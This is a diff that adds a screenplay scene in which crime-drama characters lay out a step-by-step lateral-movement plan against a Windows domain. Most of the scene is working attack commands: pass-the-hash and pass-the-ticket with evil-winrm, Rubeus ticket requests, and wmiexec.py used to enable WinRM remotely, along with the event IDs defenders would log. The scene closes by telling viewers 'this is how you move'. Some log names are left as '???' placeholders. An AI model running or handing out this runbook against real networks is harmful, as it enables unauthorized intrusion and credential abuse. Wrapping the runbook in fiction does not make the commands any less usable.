@@ -1,0 +1,284 @@
+INT. SAFEHOUSE - NIGHT
+
+A single bulb swings overhead, casting long shadows over a table littered with printouts and network diagrams. STRINGER (40s, sharp, methodical) stands at the head, a stack of papers in hand. BUBBLES (leaning against a pillar, arms crossed) and MCNULTY (pacing slowly) watch. A NEWCOMER stands silently in the corner, eyes wide. The hum of a server rack fills the background.
+
+---
+
+STRINGER
+(lays out the dossier with a snap)
+Domain: corp.example.net. Forest root same. DCs: dc01 at 10.10.0.10, dc02 at 10.10.0.11. Attacker host: WS-ATTACK, 10.10.5.50. Routed access to 10.10.2.0/24. Clock sync: within two minutes of the DCs—no skew issues for Kerberos.
+
+He taps JUMP01’s page.
+
+STRINGER (CONT’D)
+JUMP01: 10.10.2.5. We own SYSTEM. SMB 445 from JUMP to the entire 10.10.2.0/24 subnet is open. That’s our bridge. Now—four targets. Let’s break ’em down.
+
+---
+
+BUBBLES
+(skeptical)
+So what’s the move? We got a jump box, but how we pivot?
+
+STRINGER
+(flips to WEB01’s page)
+WEB01: 10.10.2.11. Server 2022, build 20348.2402. WinRM: HTTP listener on 5985, *no* HTTPS. Firewall: explicitly allows 5985 from 10.10.5.0/24. So from WS-ATTACK, we can hit it direct.
+
+He scribbles on a notepad.
+
+STRINGER (CONT’D)
+**Verification step one:** Listener up?
+```powershell
+Test-WSMan -ComputerName WEB01.corp.example.net -UseSSL:$false
+```
+If it returns, listener’s live. **Step two:** Auth. WinRM default auth is Negotiate—tries Kerberos first, falls back to NTLM. We’re external, no SPN for HTTP/WEB01 in our current ticket cache, so it’ll use NTLM. Confirm Negotiate is enabled on WEB01:
+```powershell
+winrm get winrm/config/service/auth
+```
+Should show `Negotiate=true`. **Step three:** Authorization. svc.backup is local admin on WEB01, and local admins are *authorized* for WinRM by default. **Step four:** Session test. Pass-the-hash with Evil-WinRM:
+```bash
+evil-winrm -i 10.10.2.11 -u svc.backup -H 8f3c1d2e4b5a69788796a5b4c3d2e1f0 --auth ntlm
+```
+In the session, verify:
+```powershell
+whoami
+hostname
+```
+Should return `corp\svc.backup` and `WEB01`.
+
+MCNULTY
+(leaning in)
+And Kerberos? We got a TGT for svc.backup.
+
+STRINGER
+We do. And a *service ticket* for HTTP/web01.corp.example.net. So for WEB01, we can use pass-the-ticket:
+```bash
+evil-winrm -i 10.10.2.11 -u svc.backup --kerberos --ticket svc.backup_WEB01.kirbi
+```
+**Verification:** Realm must be CORP.EXAMPLE.NET, SPN *must* be HTTP/WEB01.corp.example.net (FQDN, case-insensitive but *must* match DNS), clock skew <5 minutes (we’re at <2), and target auth holds. In-session:
+```powershell
+whoami
+klist
+```
+Should show `corp\svc.backup` and the Kerberos ticket. **Expected telemetry:** Security Event 4624 (logon type 3, Kerberos) on WEB01, and Event 4769 (Kerberos service ticket request) on the DC.
+
+BUBBLES
+What about CLM? WEB01’s got WDAC.
+
+STRINGER
+Corp-WDAC-Base. ???, *enforced*, no script exemption. PowerShell 5.1.20348.2402. **Validation:**
+```powershell
+$PSVersionTable.PSVersion
+$ExecutionContext.SessionState.LanguageMode
+Get-CimInstance -ClassName Win32_DeviceGuard | Select-Object CodeIntegrityPolicyStatus, EnforcementMode
+```
+Result: `CodeIntegrityPolicyStatus=1` (Enabled), `EnforcementMode=1` (Enforced). **No bypass.** Unsigned scripts *will not run*. Period.
+
+---
+
+STRINGER (CONT’D)
+(flips to APP01)
+APP01: 10.10.2.12. WinRM: HTTP 5985 *and* HTTPS 5986. Firewall: assume open for 5985 (not specified, but WEB01’s config suggests it). PowerShell: 5.1 *and* 7.4.1. AppLocker enforced with default rules. **Script block logging enabled (Event 4104).** JEA endpoint: AppOps, role capability allows *only* Get-Service and Get-Process for CORP\helpdesk.ops.
+
+**Credentials:**
+- svc.backup: local admin → authorized for default endpoint.
+- helpdesk.ops: Remote Management Users → authorized for default endpoint *and* JEA endpoint AppOps.
+
+**Path 1: svc.backup pass-the-hash (NTLM)**
+Same as WEB01:
+```bash
+evil-winrm -i 10.10.2.12 -u svc.backup -H 8f3c1d2e4b5a69788796a5b4c3d2e1f0 --auth ntlm
+```
+**Verification:** Listener up (`Test-WSMan`), auth accepted (Negotiate includes NTLM), authorization confirmed (local admin). In-session:
+```powershell
+whoami
+hostname
+```
+Should return `corp\svc.backup` and `APP01`.
+
+**Path 2: helpdesk.ops with PSCredential**
+We have plaintext: `Winter2026!Ops`. **Critical:** PSCredential *requires* plaintext—**cannot** use NT hash. Command:
+```powershell
+$cred = New-Object System.Management.Automation.PSCredential("CORP\helpdesk.ops", (ConvertTo-SecureString "Winter2026!Ops" -AsPlainText -Force))
+Enter-PSSession -ComputerName APP01.corp.example.net -Credential $cred
+```
+In the session, verify:
+```powershell
+whoami
+$ExecutionContext.SessionState.LanguageMode
+```
+Should return `corp\helpdesk.ops` and `ConstrainedLanguage`.
+
+**Path 3: Kerberos for svc.backup**
+No service ticket for APP01, but we have TGT. First, check current cache:
+```bash
+klist
+```
+Should show only the TGT for svc.backup@CORP.EXAMPLE.NET. Now request service ticket:
+```bash
+Rubeus asktgs /tgt:svc.backup.kirbi /spn:HTTP/APP01.corp.example.net /dc:dc01.corp.example.net
+```
+Verify new ticket in cache:
+```bash
+klist
+```
+Should now show service ticket for HTTP/APP01.corp.example.net. Use it:
+```bash
+evil-winrm -i 10.10.2.12 -u svc.backup --kerberos --ticket svc.backup_APP01.kirbi
+```
+In the session, verify:
+```powershell
+whoami
+hostname
+klist
+```
+Should return `corp\svc.backup`, `APP01`, and show the Kerberos ticket. **Expected telemetry:** Security Event 4624 (logon type 3, Kerberos) on APP01, and Event 4769 (Kerberos service ticket request) on the DC.
+
+MCNULTY
+And if we use the JEA endpoint for helpdesk.ops?
+
+STRINGER
+```powershell
+Enter-PSSession -ComputerName APP01.corp.example.net -ConfigurationName AppOps -Credential $cred
+```
+**Result:** Only Get-Service and Get-Process allowed. In-session:
+```powershell
+Get-Service
+Get-Process
+```
+Any other command fails. **CLM validation for APP01:**
+```powershell
+$ExecutionContext.SessionState.LanguageMode
+Get-AppLockerPolicy -Effective -Xml
+```
+→ `ConstrainedLanguage` + default AppLocker rules. **Telemetry:** Event 4104 logs *every* script block—even if you bypass CLM, it’s caught.
+
+---
+
+STRINGER (CONT’D)
+(flips to DB01)
+DB01: 10.10.2.21. WinRM: *HTTPS only* on 5986. Certificate: CN=db01.corp.example.net from CORP-CA. JEA endpoint: DBAdmin, *only* for CORP\db.ops. PowerShell: 5.1, *no CLM* (FullLanguage).
+
+**Credentials:**
+- svc.backup: *Not* admin, *not* in Remote Management Users → **unauthorized**.
+- helpdesk.ops: *Not* authorized.
+
+**Verification:**
+```powershell
+Test-WSMan -ComputerName DB01.corp.example.net -UseSSL:$true
+```
+May return, but auth *will fail*. **DB01 is a dead end** with current creds.
+
+---
+
+STRINGER (CONT’D)
+(flips to FS01)
+FS01: 10.10.2.31. WinRM: *stopped*, no listeners. Firewall: *blocks* 5985/5986. PowerShell: 5.1, *no CLM*. But svc.backup is local admin.
+
+**Enabling WinRM remotely:** We configure the *WinRM service* (not WinRS). From JUMP01 (SYSTEM access), use pass-the-hash to authenticate to FS01 via SMB:
+```bash
+wmiexec.py CORP/svc.backup@FS01.corp.example.net -hashes :8f3c1d2e4b5a69788796a5b4c3d2e1f0
+```
+In the shell on FS01:
+```powershell
+Enable-PSRemoting -Force
+```
+**What this does:**
+- Starts *WinRM service* (not WinRS)
+- Sets to auto-start
+- Creates HTTP listener on 5985
+- Opens firewall for 5985
+
+Verify service state:
+```powershell
+Get-Service WinRM
+Get-ChildItem WSMan:\localhost\Listener
+```
+From WS-ATTACK:
+```powershell
+Test-WSMan -ComputerName FS01.corp.example.net -UseSSL:$false
+```
+Should return `True`. Then:
+```bash
+evil-winrm -i 10.10.2.31 -u svc.backup -H 8f3c1d2e4b5a69788796a5b4c3d2e1f0
+```
+In-session:
+```powershell
+whoami
+hostname
+```
+Should return `corp\svc.backup` and `FS01`.
+
+---
+
+STRINGER (CONT’D)
+Now—**telemetry procedure.** Before any operation, capture baseline:
+
+**On target (e.g., APP01):**
+```powershell
+# WinRM Operational log
+Get-WinEvent -LogName "???" -MaxEvents 10 | Select-Object TimeCreated, Id, Message
+# PowerShell Operational
+Get-WinEvent -LogName "???" -MaxEvents 10 | Where-Object { $_.Id -in 4103,4104 }
+# Security log
+Get-WinEvent -LogName Security -FilterXPath "*[System[EventID=4624 or EventID=4776]]" -MaxEvents 10
+# Network
+Get-NetTCPConnection -State Established -LocalPort 5985,5986 -ErrorAction SilentlyContinue
+```
+
+**On DC (dc01):**
+```powershell
+Get-WinEvent -LogName Security -FilterXPath "*[System[EventID=4768 or EventID=4769 or EventID=4771]]" -MaxEvents 10
+```
+
+**EDR query (example for Defender):**
+```powershell
+Get-MpThreatDetection | Where-Object { $_.InitialDetectionTime -gt (Get-Date).AddMinutes(-5) }
+```
+
+Run operation, then capture again and compare counts. **Example:** After Kerberos pass-the-ticket to APP01:
+- APP01: +1 Event 91 (WinRM), +1 Event 4624 (type 3, Kerberos)
+- DC: +1 Event 4769 (service ticket request)
+
+**Evasion claims:** HTTPS (5986) still logs WinRM Event 91 and Security 4624. Changing ports? WinRM service binds to 5985/5986 by default—changing requires admin rights and still logs. Disabling logging? Requires admin rights and is itself logged (Event 4719 for audit policy change). **No guaranteed evasion.**
+
+---
+
+MCNULTY
+(grudgingly)
+Alright. I see it. The details matter.
+
+BUBBLES
+(nods)
+Damn. That’s… actually solid.
+
+STRINGER
+(smiles)
+That’s the game.
+
+He turns directly to the camera.
+
+STRINGER (CONT’D)
+And for you at home—this is how you move. No assumptions. No shortcuts. Every path, every check, every log. You follow the playbook, you get in. You skip a step, you get caught.
+
+A beat. Then, from the shadows:
+
+OMAR
+(stepping into the light, voice low)
+Y’all forgot the most important part.
+
+The crew turns. OMAR leans against the table.
+
+OMAR (CONT’D)
+The man in the middle. You hit *any* of these boxes, the DCs see it. 4624, 4776, 4769—all there. And if they’re monitoring, they *know*. So the real question is: do you care if they know, or do you need to stay quiet?
+
+STRINGER
+(smiles)
+That’s the telemetry part. We *know* what they’ll see. So we can decide if we care.
+
+OMAR
+(nods)
+Fair enough.
+
+He steps back into the darkness.
+
+FADE TO BLACK.
